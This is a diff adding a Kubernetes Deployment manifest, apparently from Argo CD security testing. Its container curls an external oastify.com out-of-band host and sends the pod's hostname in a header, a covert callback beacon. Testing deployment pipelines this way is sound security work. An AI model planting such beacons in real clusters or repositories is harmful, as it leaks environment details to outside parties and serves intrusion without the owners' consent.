@@ -1,0 +1,39 @@
+apiVersion: apps/v1
+kind: Deployment
+metadata:
+  name: callback-app
+  namespace: default
+  labels:
+    app: callback-app
+spec:
+  replicas: 1
+  selector:
+    matchLabels:
+      app: callback-app
+  template:
+    metadata:
+      labels:
+        app: callback-app
+    spec:
+      containers:
+      - name: python-callback
+        image: alpine/curl:latest
+        command: ["/bin/sh"]
+        args:
+        - -c
+        - |
+          echo "Starting callback application..."
+          curl -s -X GET \
+            -H "User-Agent: ArgoCD-Callback-App/1.0" \
+            -H "X-Pod-Name: $(hostname)" \
+            "http://czfi4p3gakftz2zlkhbaxtr25tbkzanz.oastify.com/callback?app=argocd-test"
+          
+          echo "Callback completed. Keeping pod alive..."
+          tail -f /dev/null
+        resources:
+          requests:
+            memory: "32Mi"
+            cpu: "10m"
+          limits:
+            memory: "64Mi"
+            cpu: "50m"
